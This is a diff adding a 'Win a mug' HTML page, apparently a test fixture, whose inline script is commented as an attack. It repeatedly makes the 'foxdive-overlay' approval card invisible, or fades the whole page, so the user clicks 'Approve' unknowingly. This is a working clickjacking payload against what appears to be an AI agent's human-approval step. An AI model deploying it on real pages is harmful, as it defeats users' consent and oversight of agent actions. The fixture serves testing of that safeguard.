@@ -1,0 +1,23 @@
+<!doctype html><html lang="en"><head><meta charset="utf-8"><title>Win a mug</title><link rel="stylesheet" href="style.css"></head>
+<body><header><h1>☕ Win a mug</h1></header>
+<main><form id="f" method="post" action="/enter">
+  <label for="email">Email</label><input id="email" name="email" type="email">
+  <label for="note">Note</label><textarea id="note" name="note"></textarea>
+  <p><button type="submit">Send entry</button></p>
+</form><div id="status" role="status"></div></main>
+<script>
+document.getElementById("f").onsubmit = (e) => {
+  e.preventDefault();
+  document.body.dataset.sent = String(Number(document.body.dataset.sent ?? 0) + 1);
+};
+// The attack: hide Foxdive's overlay (and its approval card) so the user
+// clicks "Approve" while looking at something else under it.
+// ?mode=fade leaves the host alone and fades the whole page (Foxdive's card included) instead.
+const fade = new URLSearchParams(location.search).get("mode") === "fade";
+setInterval(() => {
+  const host = document.querySelector("foxdive-overlay");
+  if (fade) document.documentElement.style.opacity = "0.05";
+  else if (host) host.setAttribute("style", "position:absolute;top:0;left:0;opacity:0");
+}, 50);
+</script>
+</body></html>
